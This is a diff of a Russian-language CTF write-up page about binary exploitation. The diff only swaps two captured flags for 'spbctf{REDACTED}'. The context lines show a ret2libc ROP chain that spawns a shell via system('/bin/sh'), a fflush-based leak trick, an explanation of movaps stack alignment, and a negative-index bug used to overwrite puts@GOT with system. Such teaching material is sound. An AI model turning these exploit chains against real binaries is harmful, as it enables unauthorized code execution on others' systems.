@@ -170,7 +170,7 @@ assert base & 0xfff == 0, "кривая утечка (ch1/ch2)"
 BINSH = next(libc.search(b"/bin/sh\\0"))
 chain2 = p64(POP_RDI) + p64(base + BINSH) + p64(RET) + p64(base + libc.symbols["system"])
 stage(pad + chain2)                    # -> шелл, cat /flag.txt
-# -> spbctf{h3ll0_600dby3_0r_5y573m}` },
+# -> spbctf{REDACTED}` },
         { type: 'sub', text: 'movaps: почему на удалёнке сигсег, а локально работает' },
         { type: 'p', text: 'Классический симптом: локально шелл появляется, на удалёнке — SIGSEGV внутри `system`. Причина: внутри system есть `movaps` — инструкция, требующая **16-байтного выравнивания** адреса. По ABI при обычном `call` в момент входа в функцию `rsp % 16 == 8` (call уложил адрес возврата). При ROP-входе через `ret` выравнивание зависит от того, сколько qword-ов прошла цепочка — и может оказаться «неверным» (0 вместо 8). Лечение: один лишний `ret`-гаджет посередине — он сдвигает rsp ровно на 8 байт и переворачивает выравнивание. Прогоним обе цепочки по шагам:' },
         { type: 'code', title: 'Симуляция выравнивания: цепочка без и с ret-гаджетом', lang: 'python', runnable: true, code: `chain_start = 0x7FFD3B4A7B78           # rsp в момент старта цепочки (rsp%16==8)
@@ -196,7 +196,7 @@ base = sysv - libc.symbols["system"]
 assert base & 0xfff == 0
 # НЕ ждать промпт "Your last words: " - он тоже не флашится!
 io.send(p64(base + libc.symbols["fflush"]))    # fflush(stdout) выбросит буфер с флагом
-# -> spbctf{5dbdc152ef4be37efde7066f45705c55}` },
+# -> spbctf{REDACTED}` },
         { type: 'sub', text: 'word_storage (11671): отрицательный индекс' },
         { type: 'p', text: 'Хранилище слов с индексом `data + 8*idx`, где `idx` знаковый и не проверяется. Одна дыра даёт всё: `puts(data + 8*idx)` — произвольное чтение, `strcpy(data + 8*idx, word)` — произвольная запись (6 байт + NUL). Смещение индекса считается в байтах и делится на 8: GOT `puts` на `0x404020`, массив `data` на `0x4040a0` — индекс $(0x404020 - 0x4040a0)/8 = -16$. Дальше классика ret2libc без ROP вообще: утекли `puts@GOT` -> посчитали `system` -> записали `system` поверх `puts@GOT` (Partial RELRO!) -> положили `"/bin/sh"` в `data[0]` -> обычный `puts(data[0])` превращается в `system("/bin/sh")`.' },
         { type: 'sub', text: 'Ещё два способа утечки: secret и wrong name' },
